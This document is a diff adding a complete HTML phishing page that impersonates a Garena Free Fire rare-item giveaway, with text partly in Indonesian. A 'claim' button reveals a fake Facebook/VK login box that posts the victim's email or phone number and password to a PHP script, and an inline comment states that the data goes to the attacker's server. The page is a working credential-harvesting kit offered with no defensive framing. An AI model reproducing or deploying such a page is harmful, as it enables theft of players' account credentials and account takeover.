@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Garena Free Fire - Claim Your Rare Item!</title>
+    <style>
+        body { background: #000; color: #fff; font-family: 'Segoe UI', sans-serif; text-align: center; margin: 0; }
+        .header { background: linear-gradient(to right, #ff8c00, #ff4500); padding: 15px; font-weight: bold; }
+        .container { padding: 20px; }
+        .item-card { border: 2px solid #ff8c00; border-radius: 10px; padding: 10px; margin: 10px auto; width: 80%; max-width: 300px; background: #111; }
+        .item-card img { width: 100%; border-radius: 5px; }
+        .btn-claim { background: #ff4500; color: #fff; border: none; padding: 10px 25px; border-radius: 5px; cursor: pointer; font-weight: bold; margin-top: 10px; }
+        .login-box { display: none; position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%); background: #fff; color: #333; padding: 20px; border-radius: 8px; width: 90%; max-width: 350px; box-shadow: 0 0 20px #000; }
+        input { width: 90%; padding: 10px; margin: 5px 0; border: 1px solid #ccc; border-radius: 4px; }
+    </style>
+</head>
+<body>
+
+<div class="header">FREE FIRE EVENT: RARE ITEM REWARD</div>
+
+<div class="container">
+    <div class="item-card">
+        <img src="https://via.placeholder.com" alt="Rare Item">
+        <p>M1887 - Golden Glare</p>
+        <button class="btn-claim" onclick="showLogin()">AMBIL SEKARANG</button>
+    </div>
+</div>
+
+<!-- Fake Login Box -->
+<div id="loginBox" class="login-box">
+    <h3>Login to Claim</h3>
+    <p>Hubungkan akun untuk menerima item</p>
+    <form action="simpan_data.php" method="POST"> <!-- Data dikirim ke server attacker -->
+        <input type="text" name="email" placeholder="Email/Phone Number" required>
+        <input type="password" name="password" placeholder="Password" required>
+        <button type="submit" class="btn-claim" style="width: 100%;">LOGIN FB / VK</button>
+    </form>
+</div>
+
+<script>
+    function showLogin() {
+        document.getElementById('loginBox').style.display = 'block';
+    }
+</script>
+
+</body>
+</html>
